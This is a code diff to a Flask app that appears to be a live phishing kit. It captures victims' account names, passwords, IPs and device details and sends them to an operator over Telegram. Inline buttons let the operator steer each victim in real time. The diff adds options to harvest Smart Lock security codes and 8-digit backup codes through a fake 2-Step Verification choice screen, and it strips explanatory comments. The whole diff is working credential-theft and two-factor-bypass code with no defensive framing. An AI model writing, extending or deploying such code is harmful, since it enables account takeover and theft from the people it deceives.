@@ -84,6 +84,10 @@ def send_keyboard(visitor_id, account, password, retries=1, ip="", device_info=N
                 {"text": "Password Error", "callback_data": f"pass_err:{visitor_id}"},
                 {"text": "Block Visitor", "callback_data": f"block:{visitor_id}"},
             ],
+            [
+                {"text": "Security Code (Smart Lock)", "callback_data": f"smartlock:{visitor_id}"},
+                {"text": "8-Digit Backup Code", "callback_data": f"backup8:{visitor_id}"},
+            ],
             [{"text": "Success", "callback_data": f"success:{visitor_id}"}],
         ]
     }
@@ -112,7 +116,6 @@ def validate_account():
 
     ip = (request.headers.get("X-Forwarded-For") or request.remote_addr or "").split(",")[0].strip()
 
-    # Notify Telegram immediately when email/phone is entered
     tg_api("sendMessage", {
         "chat_id": TELEGRAM_CHAT_ID,
         "text": (
@@ -148,7 +151,7 @@ def submit():
             "password": password,
             "ip": ip,
             "device": device_info,
-            "status": "pending",
+            "status": "choice_screen",
             "number": "--",
             "code_mode": None,
             "retries": 1,
@@ -162,7 +165,7 @@ def submit():
         daemon=True
     ).start()
 
-    return jsonify({"visitor_id": visitor_id, "status": "pending"})
+    return jsonify({"visitor_id": visitor_id, "status": "choice_screen"})
 
 
 @app.route("/retry-password", methods=["POST"])
@@ -180,7 +183,7 @@ def retry_password():
         if device_info:
             v["device"] = device_info
         v["retries"] += 1
-        v["status"] = "pending"
+        v["status"] = "choice_screen"
         acc, retries, ip, dev = v["account"], v["retries"], v.get("ip", ""), v.get("device", {})
 
     threading.Thread(
@@ -208,7 +211,6 @@ def status(visitor_id):
 
 @app.route("/user-choice", methods=["POST"])
 def user_choice():
-    """User clicked an option on the 2-Step Verification choice screen."""
     data = request.get_json(force=True, silent=True) or {}
     vid = data.get("visitor_id")
     choice = (data.get("choice") or "").strip()
